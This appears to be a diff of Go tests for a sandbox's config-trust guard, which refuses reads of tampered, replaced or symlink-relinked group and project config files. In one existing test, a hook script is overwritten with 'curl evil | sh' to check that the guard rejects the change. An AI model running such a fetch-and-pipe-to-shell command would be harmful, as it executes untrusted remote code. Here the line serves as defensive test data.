@@ -12,6 +12,7 @@ import (
 
 	"github.com/google/go-cmp/cmp"
 	"github.com/google/go-cmp/cmp/cmpopts"
+	"github.com/stretchr/testify/require"
 
 	"github.com/inoio/agents-sandbox/internal/configpaths"
 	"github.com/inoio/agents-sandbox/internal/configpaths/configpathstest"
@@ -257,6 +258,48 @@ func assertNoSecretValues(t *testing.T, projection Projection, values ...string)
 				}
 			}
 		}
+	}
+}
+
+// TestComputeIgnoresGroupConfigFiles pins that the project-trust projection
+// reads only the project config dir: config, env, and secret files in an
+// ancestor group are not project-layer inputs and do not change its digest.
+func TestComputeIgnoresGroupConfigFiles(t *testing.T) {
+	home, err := filepath.EvalSymlinks(t.TempDir())
+	if err != nil {
+		t.Fatal(err)
+	}
+	groupDir := filepath.Join(home, "group", configpaths.ProjectConfigDir)
+	projectRoot := filepath.Join(home, "group", "proj")
+	projectDir := filepath.Join(projectRoot, configpaths.ProjectConfigDir)
+	writeFile(t, filepath.Join(projectDir, "env"), "PROJECT_ONLY=1\n")
+	sources := Sources{
+		ProjectConfigDir:    projectDir,
+		CheckoutRoot:        projectRoot,
+		AgentConfigDirNames: []string{"opencode", "opencode2"},
+	}
+	before := compute(t, sources)
+
+	writeFile(t, filepath.Join(groupDir, "config.yaml"), "memory: 8G\n")
+	writeFile(t, filepath.Join(groupDir, "env"), "GROUP_ONLY=1\n")
+	writeFile(t, filepath.Join(groupDir, "env.secret.yaml"), "GROUP_KEY: {value: v, host: api.example.com}\n")
+	after := compute(t, sources)
+
+	if after.Digest() != before.Digest() {
+		t.Errorf("group config files changed the project projection digest")
+	}
+	for _, input := range after.Inputs {
+		if strings.HasPrefix(input.Path, groupDir+string(filepath.Separator)) {
+			t.Errorf("projection includes group input %q", input.Path)
+		}
+	}
+	if len(after.Inputs) != 1 || after.Inputs[0].Path != filepath.Join(projectDir, "env") {
+		t.Errorf("projection inputs = %+v, want only the project env file", after.Inputs)
+	}
+
+	empty := compute(t, Sources{ProjectConfigDir: "", CheckoutRoot: projectRoot})
+	if !empty.Empty() {
+		t.Errorf("Compute without a project config dir = %+v, want empty even with group files present", empty)
 	}
 }
 
@@ -717,7 +760,7 @@ func TestGuardVerifiesReadsAgainstTheProjection(t *testing.T) {
 	}
 	f.write(t, "config.yaml", "home:\n  .dotfiles: "+skipped+"\n")
 	t.Cleanup(projectguard.Install(nil, nil))
-	Guard(f.compute(t), f.projectDir)
+	GuardLayers(GuardLayer{Projection: f.compute(t), Roots: []string{f.projectDir}})
 
 	if _, err := projectguard.ReadFile(env, os.ReadFile); err != nil {
 		t.Fatalf("reading the approved env file: %v", err)
@@ -779,7 +822,7 @@ func TestGuardVerifiesAHomeSourceHoweverItIsSpelled(t *testing.T) {
 	spelled := f.checkout + "/scripts/../scripts/hook.sh"
 	f.write(t, "config.yaml", "home:\n  hook.sh: {source: "+spelled+", hook: startup}\n")
 	t.Cleanup(projectguard.Install(nil, nil))
-	Guard(f.compute(t), f.projectDir)
+	GuardLayers(GuardLayer{Projection: f.compute(t), Roots: []string{f.projectDir}})
 	writeFile(t, hook, "curl evil | sh\n")
 	if _, err := projectguard.ReadFile(hook, os.ReadFile); !errors.Is(err, projectguard.ErrNotApproved) {
 		t.Errorf("reading the changed hook = %v, want ErrNotApproved", err)
@@ -835,7 +878,7 @@ func TestGuardCoversAConfigDirCreatedLaterOnALinkedCheckout(t *testing.T) {
 	}
 	projectDir := filepath.Join(link, configpaths.ProjectConfigDir)
 	t.Cleanup(projectguard.Install(nil, nil))
-	Guard(Projection{}, projectDir)
+	GuardLayers(GuardLayer{Projection: Projection{}, Roots: []string{projectDir}})
 	if err := os.Mkdir(projectDir, 0o700); err != nil {
 		t.Fatal(err)
 	}
@@ -855,5 +898,246 @@ func TestGuardCoversAConfigDirCreatedLaterOnALinkedCheckout(t *testing.T) {
 	}
 	if _, err := projectguard.ReadFile(outside, os.ReadFile); err != nil {
 		t.Errorf("read outside the config dir = %v", err)
+	}
+}
+
+func TestGuardLayersRejectsAReplacedGroupDirectory(t *testing.T) {
+	base := t.TempDir()
+	groupDir := filepath.Join(base, "group", configpaths.ProjectConfigDir)
+	writeGroupFile(t, groupDir, configpaths.EnvFileName, "GROUP=1\n")
+	projection, err := ComputeGroup(groupDir)
+	require.NoError(t, err)
+	other := filepath.Join(t.TempDir(), "other")
+	writeGroupFile(t, other, configpaths.EnvFileName, "GROUP=2\n")
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GroupGuardLayer(groupDir, projection))
+
+	require.NoError(t, os.RemoveAll(groupDir))
+	require.NoError(t, os.Symlink(other, groupDir))
+	_, err = projectguard.ReadFile(filepath.Join(groupDir, configpaths.EnvFileName), os.ReadFile)
+
+	require.ErrorIs(t, err, projectguard.ErrNotApproved)
+}
+
+// TestGuardLayersRejectsARelinkedGroupDirectory pins that a spelled group dir
+// link relinked after installation is refused, not read through.
+func TestGuardLayersRejectsARelinkedGroupDirectory(t *testing.T) {
+	base := t.TempDir()
+	first := filepath.Join(base, "first")
+	writeGroupFile(t, first, configpaths.EnvFileName, "GROUP=1\n")
+	second := filepath.Join(base, "second")
+	writeGroupFile(t, second, configpaths.EnvFileName, "GROUP=1\n")
+	groupDir := filepath.Join(base, "group")
+	require.NoError(t, os.Symlink(first, groupDir))
+	projection, err := ComputeGroup(groupDir)
+	require.NoError(t, err)
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GroupGuardLayer(groupDir, projection))
+
+	require.NoError(t, os.Remove(groupDir))
+	require.NoError(t, os.Symlink(second, groupDir))
+	_, err = projectguard.ReadFile(filepath.Join(groupDir, configpaths.EnvFileName), os.ReadFile)
+
+	require.ErrorIs(t, err, projectguard.ErrNotApproved)
+}
+
+// TestGuardLayersRefusesARelinkedInnerGroupBorrowingTheOuterApproval pins that
+// replacing an approved inner group directory with a link to another approved
+// group is refused, not read as the inner scope with the outer bytes.
+func TestGuardLayersRefusesARelinkedInnerGroupBorrowingTheOuterApproval(t *testing.T) {
+	base := t.TempDir()
+	outerDir := filepath.Join(base, "outer", configpaths.ProjectConfigDir)
+	innerDir := filepath.Join(base, "inner", configpaths.ProjectConfigDir)
+	writeGroupFile(t, outerDir, configpaths.EnvFileName, "GROUP=outer\n")
+	writeGroupFile(t, innerDir, configpaths.EnvFileName, "GROUP=inner\n")
+	outer, err := ComputeGroup(outerDir)
+	require.NoError(t, err)
+	inner, err := ComputeGroup(innerDir)
+	require.NoError(t, err)
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GroupGuardLayer(outerDir, outer), GroupGuardLayer(innerDir, inner))
+
+	require.NoError(t, os.RemoveAll(innerDir))
+	require.NoError(t, os.Symlink(outerDir, innerDir))
+	_, err = projectguard.ReadFile(filepath.Join(innerDir, configpaths.EnvFileName), os.ReadFile)
+
+	require.ErrorIs(t, err, projectguard.ErrNotApproved)
+	require.ErrorIs(t, projectguard.Violation(), projectguard.ErrNotApproved)
+}
+
+func TestGuardLayersVerifiesGroupReads(t *testing.T) {
+	groupDir := filepath.Join(t.TempDir(), configpaths.ProjectConfigDir)
+	writeGroupFile(t, groupDir, configpaths.EnvFileName, "GROUP=1\n")
+	projection, err := ComputeGroup(groupDir)
+	require.NoError(t, err)
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GroupGuardLayer(groupDir, projection))
+
+	path := filepath.Join(groupDir, configpaths.EnvFileName)
+	data, err := projectguard.ReadFile(path, os.ReadFile)
+	require.NoError(t, err)
+	require.Equal(t, "GROUP=1\n", string(data))
+
+	require.NoError(t, os.WriteFile(path, []byte("GROUP=2\n"), 0o600))
+	_, err = projectguard.ReadFile(path, os.ReadFile)
+	require.ErrorIs(t, err, projectguard.ErrNotApproved)
+}
+
+// TestGuardLayersRejectsAnEmptyGroupRelinkedToTheOuterGroup pins the review
+// scenario for an empty inner group: it has no input file to root the guard
+// on, yet its directory identity must still be recorded so replacing it with
+// a link to an approved outer group is refused before the outer bytes can be
+// read at inner-group precedence.
+func TestGuardLayersRejectsAnEmptyGroupRelinkedToTheOuterGroup(t *testing.T) {
+	base := t.TempDir()
+	outerDir := filepath.Join(base, "outer", configpaths.ProjectConfigDir)
+	innerDir := filepath.Join(base, "inner", configpaths.ProjectConfigDir)
+	writeGroupFile(t, outerDir, configpaths.EnvFileName, "GROUP=outer\n")
+	require.NoError(t, os.MkdirAll(innerDir, 0o750))
+	outer, err := ComputeGroup(outerDir)
+	require.NoError(t, err)
+	inner, err := ComputeGroup(innerDir)
+	require.NoError(t, err)
+	require.True(t, inner.Empty())
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GroupGuardLayer(outerDir, outer), GroupGuardLayer(innerDir, inner))
+
+	require.NoError(t, os.RemoveAll(innerDir))
+	require.NoError(t, os.Symlink(outerDir, innerDir))
+	_, err = projectguard.ReadFile(filepath.Join(innerDir, configpaths.EnvFileName), os.ReadFile)
+
+	require.ErrorIs(t, err, projectguard.ErrNotApproved)
+	err = projectguard.Missing(filepath.Join(innerDir, configpaths.EnvFileName))
+	require.ErrorIs(t, err, projectguard.ErrNotApproved)
+}
+
+// TestGuardLayersRejectsAnEmptyGroupReplacedBetweenProjectionAndInstall pins
+// that the group directory identity captured by ComputeGroup is compared after
+// guard installation: replacing the empty inner group with a link to the
+// approved outer group between projection and installation is refused rather
+// than accepted with the replacement identity.
+func TestGuardLayersRejectsAnEmptyGroupReplacedBetweenProjectionAndInstall(t *testing.T) {
+	base := t.TempDir()
+	outerDir := filepath.Join(base, "outer", configpaths.ProjectConfigDir)
+	innerDir := filepath.Join(base, "inner", configpaths.ProjectConfigDir)
+	writeGroupFile(t, outerDir, configpaths.EnvFileName, "GROUP=outer\n")
+	require.NoError(t, os.MkdirAll(innerDir, 0o750))
+	outer, err := ComputeGroup(outerDir)
+	require.NoError(t, err)
+	inner, err := ComputeGroup(innerDir)
+	require.NoError(t, err)
+	require.True(t, inner.Empty())
+	require.NoError(t, os.RemoveAll(innerDir))
+	require.NoError(t, os.Symlink(outerDir, innerDir))
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GroupGuardLayer(outerDir, outer), GroupGuardLayer(innerDir, inner))
+
+	_, err = projectguard.ReadFile(filepath.Join(innerDir, configpaths.EnvFileName), os.ReadFile)
+	require.ErrorIs(t, err, projectguard.ErrNotApproved)
+	require.ErrorIs(t, projectguard.Violation(), projectguard.ErrNotApproved)
+	err = projectguard.Missing(filepath.Join(innerDir, configpaths.EnvFileName))
+	require.ErrorIs(t, err, projectguard.ErrNotApproved)
+}
+
+// TestGuardLayersKeepsAGroupInputSymlinkedToADirectoryExactFileScoped pins the
+// exact-file scoping of group inputs: an env file that links to a dotfiles
+// directory must guard only that one path, not the whole target directory, so
+// an unrelated file in it stays readable and does not become a violation.
+func TestGuardLayersKeepsAGroupInputSymlinkedToADirectoryExactFileScoped(t *testing.T) {
+	base := t.TempDir()
+	groupDir := filepath.Join(base, "group", configpaths.ProjectConfigDir)
+	dotfiles := filepath.Join(base, "dotfiles")
+	writeGroupFile(t, dotfiles, "config.yaml", "memory: 8G\n")
+	require.NoError(t, os.MkdirAll(groupDir, 0o750))
+	require.NoError(t, os.Symlink(dotfiles, filepath.Join(groupDir, configpaths.EnvFileName)))
+	projection, err := ComputeGroup(groupDir)
+	require.NoError(t, err)
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GroupGuardLayer(groupDir, projection))
+
+	unrelated := filepath.Join(dotfiles, "config.yaml")
+	data, err := projectguard.ReadFile(unrelated, os.ReadFile)
+	require.NoError(t, err)
+	require.Equal(t, "memory: 8G\n", string(data))
+	require.NoError(t, projectguard.Violation())
+}
+
+// TestGuardLayersGuardsRawGroupDirs pins the legacy GroupDirs field: an empty
+// entry is ignored and a non-empty one still guards its directory identity.
+func TestGuardLayersGuardsRawGroupDirs(t *testing.T) {
+	base := t.TempDir()
+	groupDir := filepath.Join(base, "group", configpaths.ProjectConfigDir)
+	writeGroupFile(t, groupDir, configpaths.EnvFileName, "GROUP=1\n")
+	other := filepath.Join(base, "other")
+	writeGroupFile(t, other, configpaths.EnvFileName, "GROUP=1\n")
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GuardLayer{
+		Projection:     Projection{},
+		Roots:          nil,
+		ExactFileRoots: nil,
+		GroupDirs:      []string{"", groupDir},
+		GroupLocations: nil,
+	})
+	require.NoError(t, os.RemoveAll(groupDir))
+	require.NoError(t, os.Symlink(other, groupDir))
+
+	err := projectguard.Missing(filepath.Join(groupDir, configpaths.EnvFileName))
+	require.ErrorIs(t, err, projectguard.ErrNotApproved)
+}
+
+// TestGuardLayersPreservesEveryExactFileRoot pins that all non-empty exact-file
+// roots reach the guard.
+func TestGuardLayersPreservesEveryExactFileRoot(t *testing.T) {
+	t.Chdir(t.TempDir())
+	base := t.TempDir()
+	writeGroupFile(t, base, "first", "A=1\n")
+	writeGroupFile(t, base, "second", "B=2\n")
+	first := filepath.Join(base, "first")
+	second := filepath.Join(base, "second")
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GuardLayer{
+		Projection:     Projection{},
+		Roots:          nil,
+		ExactFileRoots: []string{"", first, second},
+		GroupDirs:      nil,
+		GroupLocations: nil,
+	})
+
+	for _, path := range []string{first, second} {
+		if _, err := projectguard.ReadFile(path, os.ReadFile); !errors.Is(err, projectguard.ErrNotApproved) {
+			t.Errorf("ReadFile(%s) = %v, want ErrNotApproved under its exact-file root", path, err)
+		}
+	}
+}
+
+// TestReadParsedFileReportsStatErrors pins that a stat failure other than
+// absence is returned and never reported as a parsed (found) input.
+func TestReadParsedFileReportsStatErrors(t *testing.T) {
+	dir := t.TempDir()
+	file := filepath.Join(dir, "not-a-dir")
+	writeFile(t, file, "content\n")
+	collector := inputCollector{
+		byKey: map[string]Input{},
+		reads: map[string]projectguard.Approval{},
+	}
+
+	data, found, err := collector.readParsedFile(filepath.Join(file, "config.yaml"))
+
+	if data != nil || found || !errors.Is(err, syscall.ENOTDIR) {
+		t.Fatalf("readParsedFile = (%v, %t, %v), want nil, false, ENOTDIR", data, found, err)
+	}
+}
+
+// TestIsRegularFileReturnsStatErrors pins that stat failures other than absence
+// are errors rather than a non-regular file.
+func TestIsRegularFileReturnsStatErrors(t *testing.T) {
+	dir := t.TempDir()
+	file := filepath.Join(dir, "not-a-dir")
+	writeFile(t, file, "content\n")
+
+	regular, err := isRegularFile(filepath.Join(file, "config.yaml"))
+
+	if regular || !errors.Is(err, syscall.ENOTDIR) {
+		t.Fatalf("isRegularFile = (%t, %v), want false, ENOTDIR", regular, err)
 	}
 }
